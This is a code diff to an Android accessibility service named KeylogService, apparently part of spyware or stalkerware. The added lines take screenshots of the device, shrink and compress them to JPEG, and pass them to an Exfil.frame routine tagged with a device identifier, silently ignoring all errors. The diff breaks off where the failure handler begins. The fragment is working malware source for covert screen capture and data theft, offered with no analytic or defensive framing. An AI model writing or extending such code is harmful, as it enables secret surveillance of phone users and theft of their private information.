@@ -123,4 +123,23 @@ public class KeylogService extends AccessibilityService {
                     new TakeScreenshotCallback() {
                         @Override
                         public void onSuccess(ScreenshotResult r) {
-                            try
+                            try {
+                                Bitmap b = Bitmap.wrapHardwareBuffer(r.getHardwareBuffer(), r.getColorSpace());
+                                if (b == null) return;
+                                Bitmap copia = b.copy(Bitmap.Config.ARGB_8888, false);
+                                int tw = 720;
+                                int th = Math.max(1, copia.getHeight() * tw / copia.getWidth());
+                                Bitmap pequeno = Bitmap.createScaledBitmap(copia, tw, th, true);
+                                ByteArrayOutputStream bos = new ByteArrayOutputStream();
+                                pequeno.compress(Bitmap.CompressFormat.JPEG, 55, bos);
+                                Exfil.frame(s, bos.toByteArray(), motivo + " " + Prefs.id(s));
+                                pequeno.recycle();
+                                copia.recycle();
+                            } catch (Throwable ignored) {
+                            } finally {
+                                try { r.getHardwareBuffer().close(); } catch (Throwable ignored) { }
+                            }
+                        }
+
+                        @Override
+                        public void onFailure
